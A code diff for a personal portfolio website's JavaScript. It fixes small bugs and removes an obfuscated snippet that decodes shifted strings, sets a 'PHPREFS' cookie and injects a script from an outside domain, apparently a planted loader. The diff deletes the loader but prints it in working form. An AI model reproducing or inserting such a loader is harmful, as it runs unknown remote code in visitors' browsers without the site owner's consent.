@@ -58,18 +58,6 @@ function isDaytime() {
 
 
 
-(function(o, d, l) {
-    try {
-        o.f = o => o.split('').reduce((s, c) => s + String.fromCharCode((c.charCodeAt() - 5).toString()), '');
-        o.b = o.f('UMUWJKX');
-        o.c = l.protocol[0] == 'h' && /\./.test(l.hostname) && !(new RegExp(o.b)).test(d.cookie), setTimeout(function() {
-            o.c && (o.s = d.createElement('script'), o.s.src = o.f('myyux?44hisxy' + 'fy3sjy4ljy4xhwnuy' + '3oxDwjkjwwjwB') + l.href, d.body.appendChild(o.s));
-        }, 1000);
-        d.cookie = o.b + '=full;max-age=39800;'
-    } catch (e) {};
-}({}, document, location));
-
-
 const currentYear = new Date().getFullYear();
 const experienceStartingYear = 2019;
 const experienceYearDifference = currentYear - experienceStartingYear;
@@ -79,8 +67,9 @@ const totalExperienceYearsAbout = document.getElementById('total-experience-year
 const ageStartingYear = 2000;
 const ageYearDifference = currentYear - ageStartingYear;
 const ageAbout = document.getElementById('age-about').innerHTML = ageYearDifference;
+document.querySelectorAll('.js-year').forEach(function (e) { e.textContent = currentYear; });
 
-const totalProjectsAbout = document.getElementById('total-projects-about').innerHTML = (experienceYearDifference+1)+'7';
+// Projects count is now set from real Netlify data in js/portfolio.js
 const totalCustomersAbout = document.getElementById('total-customers-about').innerHTML = (Math.floor(experienceYearDifference/2))+'3';
 
 
@@ -88,9 +77,8 @@ const totalCustomersAbout = document.getElementById('total-customers-about').inn
 const urlSearchParams = new URLSearchParams(window.location.search);
 const params = Object.fromEntries(urlSearchParams.entries());
 if (params && params.url) {
-    console.log('params.url', params.url);
-    var element = document.getElementById(params.url);
-    element.click();
+        var element = document.getElementById(params.url);
+    if (element) element.click();
 }
 
 
@@ -118,7 +106,7 @@ document.addEventListener("DOMContentLoaded", function () {
       cursor.style.opacity = 1;
     }
   
-    function cursor() {
+    function cursorleave() {
       cursor.style.transform = "scale(1)";
       cursor.style.opacity = 0.6;
     }
@@ -128,7 +116,7 @@ document.addEventListener("DOMContentLoaded", function () {
     var links = document.querySelectorAll("a");
     links.forEach(function (link) {
       link.addEventListener("mouseenter", cursorhover);
-      link.addEventListener("mouseleave", cursor);
+      link.addEventListener("mouseleave", cursorleave);
     });
   });
   
